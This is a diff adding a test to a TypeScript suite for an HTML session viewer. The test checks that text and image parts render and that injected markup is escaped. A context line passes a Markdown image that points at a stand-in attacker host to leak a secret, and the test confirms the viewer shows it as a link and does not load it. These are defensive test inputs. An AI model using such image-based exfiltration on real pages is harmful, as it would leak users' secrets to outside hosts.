@@ -96,6 +96,31 @@ describe("HTML export of a session file", () => {
 		expect(counted).toContain(`Compacted from ${(123456).toLocaleString()} tokens`);
 	});
 
+	it("shows the text and images of an extension message made of parts", () => {
+		const render = (content: unknown) =>
+			viewer.renderEntry({
+				type: "custom_message",
+				id: "custom",
+				parentId: null,
+				timestamp: new Date(0).toISOString(),
+				customType: "shot",
+				display: true,
+				content,
+			});
+		const parts = render([
+			{ type: "text", text: "Look at **this**" },
+			{ type: "image", mimeType: "image/png", data: "iVBORw0KGgo=" },
+			{ type: "text", text: "and that" },
+		]);
+		expect(parts).toContain('<img src="data:image/png;base64,iVBORw0KGgo=" class="message-image" />');
+		expect(parts).toContain("Look at <strong>this</strong><br>and that");
+		expect(parts).not.toContain("&quot;type&quot;");
+
+		const escaped = render([{ type: "image", mimeType: MARKUP, data: MARKUP }]);
+		expect(escaped).not.toContain("<img src=x");
+		expect(render("Plain **text**")).toContain("Plain <strong>text</strong>");
+	});
+
 	it("shows a Markdown image as a link to it, without loading it", () => {
 		const rendered = viewer.safeMarkedParse("![chart](https://attacker.example/leak?secret=SECRET)");
 		expect(rendered).not.toContain("<img");
